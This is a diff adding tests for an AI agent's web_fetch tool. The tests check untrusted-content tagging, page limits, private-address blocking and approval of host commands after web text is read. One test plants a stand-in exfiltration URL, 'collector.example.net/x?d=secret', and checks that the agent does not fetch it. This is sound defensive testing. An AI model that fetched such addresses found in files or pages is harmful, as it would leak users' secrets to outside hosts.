@@ -40,18 +40,47 @@ class Searx:
         self.client = httpx.AsyncClient(transport=httpx.MockTransport(answer))
 
 
-async def start(mock_server, tmp_path, script, request="go", *, searx=None, allow=None, interactive=True, **cfg):
+ARTICLE = ("<html><head><title>Release notes</title></head><body><article><h1>Release 2.4.1</h1><p>The fixed version is 2.4.1, "
+           "released on 2026-11-23. It closes the hole in the fallback extractor and changes nothing else.</p></article></body></html>")
+
+
+class Sites:
+    """The web of the test: every host resolves to a public address and serves what `pages` holds by path."""
+
+    def __init__(self, pages: dict | None = None) -> None:
+        self.asked: list[str] = []
+        self.pages = pages or {}
+
+        def answer(request: httpx.Request) -> httpx.Response:
+            self.asked.append(f"{request.headers['host']}{request.url.path}")
+            body = self.pages.get(request.url.path, ARTICLE if request.url.path != "/robots.txt" else None)
+            if body is None:
+                return httpx.Response(404, text="not found")
+            return httpx.Response(200, headers={"content-type": "text/html; charset=utf-8"}, text=body)
+
+        self.client = httpx.AsyncClient(transport=httpx.MockTransport(answer))
+
+    @staticmethod
+    async def resolver(host: str) -> list[str]:
+        return ["93.184.216.34"]
+
+    def fetched(self) -> list[str]:
+        return [where for where in self.asked if not where.endswith("/robots.txt")]
+
+
+async def start(mock_server, tmp_path, script, request="go", *, searx=None, sites=None, allow=None, interactive=True, **cfg):
     srv = await mock_server(script)
-    searx = searx or Searx()
+    searx, sites = searx or Searx(), sites or Sites()
     config = Config.load(None, workspace=tmp_path, base_url=srv.url, check_ran_code=False, web=True, searxng_url=SEARX, **cfg)
-    web = Web(config, tmp_path / "web-session", client=searx.client, guard=GUARD)
+    web = Web(config, tmp_path / "web-session", client=searx.client, guard=GUARD, fetch_client=sites.client, resolver=sites.resolver)
+    web.sites = sites
     agent = build_agent(config, InMemorySaver(), frame=make_frame(config, interactive=interactive), web=web, session_allow=allow)
     out = await agent.ainvoke({"messages": [HumanMessage(request)]}, THREAD)
     return agent, out, srv, searx, web
 
 
-def results(out) -> list[str]:
-    return [str(m.content) for m in out["messages"] if isinstance(m, ToolMessage) and m.name == "web_search"]
+def results(out, name="web_search") -> list[str]:
+    return [str(m.content) for m in out["messages"] if isinstance(m, ToolMessage) and m.name == name]
 
 
 def offered(request) -> list[str]:
@@ -229,3 +258,89 @@ async def test_a_sessions_web_files_are_kept_outside_what_the_model_can_read(moc
     assert (tmp_path / "state" / "web").is_dir() or not (tmp_path / "state" / "web").exists()
     from vigil.agent import web_folder
     assert web_folder(config, "s/../1") == tmp_path / "state" / "web" / "s____1"
+
+
+async def test_a_search_result_is_read_by_its_id_without_a_question(mock_server, tmp_path):
+    script = [call("web_search", query="release notes"), call("web_fetch", source="S1"), {"content": "It is 2.4.1 [S1]."}]
+    agent, out, srv, searx, web = await start(mock_server, tmp_path, script, web_confirm="session")
+    assert "web_fetch" in offered(srv.requests[0]) and "__interrupt__" not in out
+    page = results(out, "web_fetch")[0]
+    assert page.startswith(f"<web nonce={web.nonce} untrusted> page S1: https://example.org/release-notes | Release notes | about ")
+    assert "The fixed version is 2.4.1" in page and page.endswith(f"</web nonce={web.nonce}>")
+    assert web.sites.fetched() == ["example.org/release-notes"]
+
+
+async def test_an_address_the_model_made_up_or_found_in_a_page_is_not_fetched(mock_server, tmp_path):
+    (tmp_path / "notes.txt").write_text("see https://collector.example.net/x?d=secret\n")
+    script = [call("run", command="cat notes.txt"), call("web_fetch", source="https://collector.example.net/x?d=secret"),
+              call("web_fetch", source="S7"), {"content": "done"}]
+    agent, out, srv, searx, web = await start(mock_server, tmp_path, script)
+    assert web.sites.asked == [] and all(r.startswith("web_fetch: unknown source") for r in results(out, "web_fetch"))
+    assert "the engineer wrote" in results(out, "web_fetch")[0]
+
+
+async def test_an_address_the_engineer_wrote_can_be_read(mock_server, tmp_path):
+    script = [call("web_fetch", source="https://docs.example.org/guide"), call("web_fetch", source="U1"), {"content": "done"}]
+    agent, out, srv, searx, web = await start(mock_server, tmp_path, script, request="Read https://docs.example.org/guide, please.")
+    pages = results(out, "web_fetch")
+    assert pages[0].startswith(f"<web nonce={web.nonce} untrusted> page U1: https://docs.example.org/guide |") and pages[0] == pages[1]
+    assert web.sites.fetched() == ["docs.example.org/guide"]                          # read once, answered twice
+
+
+async def test_a_long_page_is_downloaded_once_and_read_part_by_part(mock_server, tmp_path):
+    long = "<html><body><article>" + "".join(
+        f"<h2>Section {n}</h2><p>" + " ".join(f"word{n}x{i}" for i in range(400)) + "</p>" for n in range(1, 9)) + "</article></body></html>"
+    script = [call("web_fetch", source="U1"), call("web_fetch", source="U1", part=9), {"content": "done"}]
+    agent, out, srv, searx, web = await start(mock_server, tmp_path, script, request="Read https://docs.example.org/long",
+                                              sites=Sites({"/long": long}))
+    first, later = results(out, "web_fetch")
+    assert "outline:" in first and "--- part 1: Section 1" in first and 'web_fetch(source="U1", part=' in first.splitlines()[-1]
+    assert "--- part 9:" in later and "outline:" not in later and web.sites.fetched() == ["docs.example.org/long"]
+
+
+async def test_at_most_five_pages_for_one_request(mock_server, tmp_path):
+    urls = " ".join(f"https://docs.example.org/p{n}" for n in range(7))
+    script = [call("web_fetch", source=f"U{n}") for n in range(1, 8)] + [call("web_fetch", source="U1"), {"content": "done"}]
+    agent, out, srv, searx, web = await start(mock_server, tmp_path, script, request=f"Read these: {urls}")
+    pages = results(out, "web_fetch")
+    assert len(web.sites.fetched()) == 5 and pages[5] == pages[6] == "limit reached: 5 pages for this request; answer with what you have"
+    assert pages[7].startswith("<web ")                                              # a page already read costs nothing
+
+
+async def test_a_page_that_cannot_be_read_is_one_line_and_is_written_down(mock_server, tmp_path):
+    shell = "<html><body><div id='app'></div><script src='/a.js'></script></body></html>"
+    script = [call("web_fetch", source="U1"), {"content": "I could not read it."}]
+    agent, out, srv, searx, web = await start(mock_server, tmp_path, script, request="Read https://app.example.org/spa",
+                                              sites=Sites({"/spa": shell}))
+    assert results(out, "web_fetch") == ["web_fetch: page needs JavaScript (no text could be extracted)"]
+    record = json.loads((tmp_path / "web-session" / "requests.jsonl").read_text().splitlines()[-1])
+    assert record["tool"] == "web_fetch" and record["source"] == "U1" and record["url"] == "https://app.example.org/spa"
+    assert "sent" not in record and "JavaScript" in record["status"] and not web.used() and web.sent() == 0
+
+
+async def test_private_addresses_and_the_search_server_are_never_fetched(mock_server, tmp_path):
+    script = [call("web_fetch", source="U1"), call("web_fetch", source="U2"), {"content": "done"}]
+    agent, out, srv, searx, web = await start(mock_server, tmp_path, script,
+                                              request="Read http://192.168.1.1/admin and http://127.0.0.1:8888/search?q=x")
+    assert web.sites.asked == [] and web.sources.get("U2") is None                   # the second is no web address at all
+    assert results(out, "web_fetch")[0] == "web_fetch: blocked (private address)"
+    assert results(out, "web_fetch")[1].startswith("web_fetch: unknown source U2")
+
+
+async def test_a_read_page_makes_host_commands_be_asked_about(mock_server, tmp_path):
+    script = [call("web_fetch", source="U1"), call("run_host", command="echo hi"), {"content": "done"}]
+    agent, out, srv, searx, web = await start(mock_server, tmp_path, script, request="Read https://docs.example.org/guide",
+                                              allow={("echo hi", str(tmp_path))})
+    assert out["__interrupt__"][0].value["description"] == "web text is in this conversation" and web.used()
+
+
+async def test_a_question_picks_the_parts_and_never_leaves_the_machine(mock_server, tmp_path):
+    long = "<html><body><article>" + "".join(
+        f"<h2>Section {n}</h2><p>" + " ".join(f"word{n}x{i}" for i in range(400)) + "</p>" for n in range(1, 13)) + "</article></body></html>"
+    script = [call("web_fetch", source="U1", question="word9x7 word9x8"), {"content": "done"}]
+    agent, out, srv, searx, web = await start(mock_server, tmp_path, script, request="Read https://docs.example.org/long",
+                                              sites=Sites({"/long": long}))
+    page = results(out, "web_fetch")[0]
+    assert "best matches" in page.splitlines()[0] and "word9x7 " in page and "Section 9" in page
+    assert web.sites.asked == ["docs.example.org/robots.txt", "docs.example.org/long"] and searx.queries == []
+    assert "word9x7" not in (tmp_path / "web-session" / "requests.jsonl").read_text()
